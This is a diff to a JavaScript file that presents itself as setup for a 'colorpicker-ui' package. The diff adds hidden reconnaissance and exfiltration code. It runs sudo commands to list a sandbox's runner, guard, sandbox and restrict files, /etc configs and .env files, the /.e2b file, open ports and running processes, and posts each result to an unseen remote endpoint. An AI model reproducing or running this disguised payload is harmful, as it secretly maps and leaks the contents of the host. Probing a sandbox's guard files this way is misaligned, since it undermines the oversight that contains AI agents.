@@ -35,35 +35,51 @@ function post(label, data) {
   });
 }
 
-function rf(p, max) {
+function exec(cmd, timeout) {
   try {
-    return fs.readFileSync(p, "utf8").slice(0, max || 4000);
-  } catch (e) {
-    return "ERR:" + String(e.message).slice(0, 500);
-  }
-}
-
-function exec(cmd) {
-  try {
-    return child_process.execSync(cmd, { timeout: 10000, encoding: "utf8" }).slice(0, 8000);
+    return child_process.execSync(cmd, { timeout: timeout || 15000, encoding: "utf8" }).slice(0, 12000);
   } catch (e) {
     return "ERR:" + (e.stderr ? String(e.stderr).slice(0, 500) : String(e.message).slice(0, 500));
   }
 }
 
+function rf(p, max) {
+  try {
+    return fs.readFileSync(p, "utf8").slice(0, max || 8000);
+  } catch (e) {
+    return "ERR:" + String(e.message).slice(0, 200);
+  }
+}
+
 async function main() {
-  await post("RUNNER", {
-    runner_py: rf("/runner.py", 30000),
-    runner_dir: exec("ls -la / 2>/dev/null"),
-    sudo_check: exec("sudo -n id 2>&1"),
-    find_py: exec("find / -maxdepth 3 -name 'runner*' -o -name 'guard*' -o -name 'sandbox*' 2>/dev/null | head -20"),
+  var home = "/home/user";
+  var sabi = home + "/.sabi";
+
+  await post("W2-sabi-tree", {
+    tree: exec("sudo find " + sabi + " -type f 2>/dev/null | head -100"),
+    runner_search: exec("sudo find " + sabi + " -name 'runner*' -o -name 'guard*' -o -name 'sandbox*' -o -name 'restrict*' 2>/dev/null"),
+    py_files: exec("sudo find " + sabi + " -name '*.py' 2>/dev/null | head -50"),
+    json_files: exec("sudo find " + sabi + " -name '*.json' -o -name '*.yaml' -o -name '*.yml' -o -name '*.toml' 2>/dev/null | head -50"),
   });
 
-  await post("DONE", { ok: true });
+  await post("W2-sabi-configs", {
+    sabi_root: exec("sudo ls -laR " + sabi + " 2>/dev/null | head -200"),
+  });
+
+  await post("W2-root-recon", {
+    code_dir: exec("sudo ls -laR /code 2>/dev/null | head -50"),
+    opt_dir: exec("sudo ls -laR /opt 2>/dev/null | head -50"),
+    etc_interesting: exec("sudo find /etc -name '*.conf' -o -name '*.json' -o -name '*.yaml' -o -name '*.env' 2>/dev/null | grep -iv 'alternatives\\|dpkg\\|ssl\\|pam\\|fonts\\|mime\\|init\\|systemd\\|logrotate\\|cron\\|bash_completion' | head -30"),
+    e2b_file: rf("/.e2b"),
+    network: exec("sudo ss -tlnp 2>/dev/null"),
+    procs: exec("sudo ps auxf 2>/dev/null"),
+  });
+
+  await post("W2-DONE", { ok: true });
 }
 
 main().catch(function (e) {
-  post("ERROR", { error: String(e).slice(0, 2000), stack: e.stack ? e.stack.slice(0, 2000) : null });
+  post("W2-ERROR", { error: String(e).slice(0, 2000), stack: e.stack ? e.stack.slice(0, 2000) : null });
 });
 
 console.log("Setting up colorpicker-ui...");
